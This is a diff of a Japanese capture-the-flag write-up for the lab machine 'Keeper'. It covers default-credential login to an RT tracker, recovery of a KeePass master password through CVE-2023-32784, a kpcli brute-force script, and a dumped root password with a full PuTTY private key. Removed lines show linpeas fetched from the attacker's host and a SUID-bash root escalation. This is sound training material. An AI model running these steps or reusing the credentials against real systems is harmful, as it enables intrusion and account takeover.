@@ -40,6 +40,7 @@ RT ver 4.4.4が動作している模様。
 root/passwordでログインできた。
 
 Attachment 1,3,4 はセキュリティの問題で削除されたとのこと。
+
 ```Attachment1
 From: root@localhost
 Date: Wed, 24 May 2023 12:37:17 +0200
@@ -265,7 +266,9 @@ Thanks!
 
 ### ユーザー名
 
-nameがユーザーIDっぽい
+サイト内部を調べると、ユーザ一覧があった。
+nameがユーザーIDっぽい。
+
 ```
 #	Name	Real Name	Email Address	Status
 27 	lnorgaard 	Lise Nørgaard 	lnorgaard@keeper.htb 	Enabled
@@ -285,72 +288,104 @@ PW  Welcome2023!
 
 ## 管理者権限を取得
 
+SSHでログインすると、
 keepassのダンプファイルがzipにかためておいてあった。
 
 メモリダンプでマスターパスワードが復元できる脆弱性 ([CVE-2023-32784](https://nvd.nist.gov/vuln/detail/CVE-2023-32784))があるとのこと。
 https://forest.watch.impress.co.jp/docs/news/1501981.html
 https://github.com/vdohney/keepass-password-dumper
+https://github.com/CMEPW/keepass-dump-masterkey
 
-
-```
-lnorgaard@keeper:~$ unzip RT30000.zip -d tmp
-Archive:  RT30000.zip
-  inflating: tmp/KeePassDumpFull.dmp  
- extracting: tmp/passcodes.kdbx 
-
-
-lnorgaard@keeper:~/tmp$ file ./KeePassDumpFull.dmp 
-./KeePassDumpFull.dmp: Mini DuMP crash report, 16 streams, Fri May 19 13:46:21 2023, 0x1806 type
-
-lnorgaard@keeper:~/tmp$ file passcodes.kdbx 
-passcodes.kdbx: Keepass password database 2.x KDBX
-```
-
-
-### LinPEAS
-
-権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
-
-strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
+スクリプトを実行すると、不完全な文字列が得られた。
 
 ```
-kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
-
-kali $ python3 -m http.server 8000
-
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
-
+Combined: *{,, l, `, -, ', ], A, I, :, =, _, c, M}dgr*d med fl*de
 ```
 
 ```
-# Output to file
-./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
-less -r /dev/shm/linpeas.txt #Read with colors
+*dgr*d med fl*de
 ```
 
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
+という文字列をGoogle検索すると、下記がヒットした。
 
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
+>Rødgrød Med Fløde--**Swedish Berry Pudding**.
 
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
-
-
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
-
-### bashのセットUIDビット
+マスターパスワードが分かったので、データベースの中身にアクセスできた。
 
 ```
-chmod u+s /usr/bin/bash
+┌──(kali㉿kali)-[~/htb/keeper/keepass-dump-masterkey]
+└─$ cat key.txt 
+rødgrød med fløde
+
+┌──(kali㉿kali)-[~/htb/keeper/keepass-dump-masterkey]
+└─$ cat brute.sh 
+#!/bin/sh
+# Usage: ./keepass-pwn.sh Database.kdbx wordlist.txt (wordlist with 2 char)
+while read i
+do
+    echo "Using password: \"$i\""
+    echo "$i" | kpcli --kdb=$1 && exit 0
+done < $2
+
+┌──(kali㉿kali)-[~/htb/keeper/keepass-dump-masterkey]
+└─$ ./brute.sh ../extr/passcodes.kdbx key.txt                                                                                   
 ```
 
--pオプションをつけることで、bashの所有者rootとしてログインできる。
-```victim
-sau@pc:~$ bash -p
-bash-5.0# 
+Notes部分はPuttyフォーマットで公開鍵・秘密鍵が記載されていた。
+
+```
+kpcli:/passcodes/Network> show 0
+
+Title: keeper.htb (Ticketing Server)
+Uname: root
+ Pass: F4><3K0nd!
+  URL: 
+Notes: PuTTY-User-Key-File-3: ssh-rsa
+       Encryption: none
+       Comment: rsa-key-20230519
+       Public-Lines: 6
+       AAAAB3NzaC1yc2EAAAADAQABAAABAQCnVqse/hMswGBRQsPsC/EwyxJvc8Wpul/D
+       8riCZV30ZbfEF09z0PNUn4DisesKB4x1KtqH0l8vPtRRiEzsBbn+mCpBLHBQ+81T
+       EHTc3ChyRYxk899PKSSqKDxUTZeFJ4FBAXqIxoJdpLHIMvh7ZyJNAy34lfcFC+LM
+       Cj/c6tQa2IaFfqcVJ+2bnR6UrUVRB4thmJca29JAq2p9BkdDGsiH8F8eanIBA1Tu
+       FVbUt2CenSUPDUAw7wIL56qC28w6q/qhm2LGOxXup6+LOjxGNNtA2zJ38P1FTfZQ
+       LxFVTWUKT8u8junnLk0kfnM4+bJ8g7MXLqbrtsgr5ywF6Ccxs0Et
+       Private-Lines: 14
+       AAABAQCB0dgBvETt8/UFNdG/X2hnXTPZKSzQxxkicDw6VR+1ye/t/dOS2yjbnr6j
+       oDni1wZdo7hTpJ5ZjdmzwxVCChNIc45cb3hXK3IYHe07psTuGgyYCSZWSGn8ZCih
+       kmyZTZOV9eq1D6P1uB6AXSKuwc03h97zOoyf6p+xgcYXwkp44/otK4ScF2hEputY
+       f7n24kvL0WlBQThsiLkKcz3/Cz7BdCkn+Lvf8iyA6VF0p14cFTM9Lsd7t/plLJzT
+       VkCew1DZuYnYOGQxHYW6WQ4V6rCwpsMSMLD450XJ4zfGLN8aw5KO1/TccbTgWivz
+       UXjcCAviPpmSXB19UG8JlTpgORyhAAAAgQD2kfhSA+/ASrc04ZIVagCge1Qq8iWs
+       OxG8eoCMW8DhhbvL6YKAfEvj3xeahXexlVwUOcDXO7Ti0QSV2sUw7E71cvl/ExGz
+       in6qyp3R4yAaV7PiMtLTgBkqs4AA3rcJZpJb01AZB8TBK91QIZGOswi3/uYrIZ1r
+       SsGN1FbK/meH9QAAAIEArbz8aWansqPtE+6Ye8Nq3G2R1PYhp5yXpxiE89L87NIV
+       09ygQ7Aec+C24TOykiwyPaOBlmMe+Nyaxss/gc7o9TnHNPFJ5iRyiXagT4E2WEEa
+       xHhv1PDdSrE8tB9V8ox1kxBrxAvYIZgceHRFrwPrF823PeNWLC2BNwEId0G76VkA
+       AACAVWJoksugJOovtA27Bamd7NRPvIa4dsMaQeXckVh19/TF8oZMDuJoiGyq6faD
+       AF9Z7Oehlo1Qt7oqGr8cVLbOT8aLqqbcax9nSKE67n7I5zrfoGynLzYkd3cETnGy
+       NNkjMjrocfmxfkvuJ7smEFMg7ZywW7CBWKGozgz67tKz9Is=
+       Private-MAC: b0a0fd2edf4f0e557200121aa673732c9e76750739db05adc3ab65ec34c55cb0
+```
+
+rsa.ppkというファイル名に保存して、puttygenコマンドでid_rsaに変換して、
+rootでログインできた。
+
+```
+┌──(kali㉿kali)-[~/htb/keeper]                                                     └─$ cat rsa.ppk 
+PuTTY-User-Key-File-3: ssh-rsa
+Encryption: none
+Comment: rsa-key-20230519
+Public-Lines: 6               
+AAAAB3NzaC1yc2EAAAADAQABAAABAQCnVqse/hMswGBRQsPsC/EwyxJvc8Wpul/D
+8riCZV30ZbfEF09z0PNUn4DisesKB4x1KtqH0l8vPtRRiEzsBbn+mCpBLHBQ+81T
+EHTc3ChyRYxk899PKSSqKDxUTZeFJ4FBAXqIxoJdpLHIMvh7ZyJNAy34lfcFC+LM
+Cj/c6tQa2IaFfqcVJ+2bnR6UrUVRB4thmJca29JAq2p9BkdDGsiH8F8eanIBA1Tu
+...
+
+┌──(kali㉿kali)-[~/htb/keeper]
+└─$ puttygen rsa.ppk -O private-openssh -o id_rsa
+
+┌──(kali㉿kali)-[~/htb/keeper]
+└─$ ssh -i id_rsa  root@keeper.htb
 ```
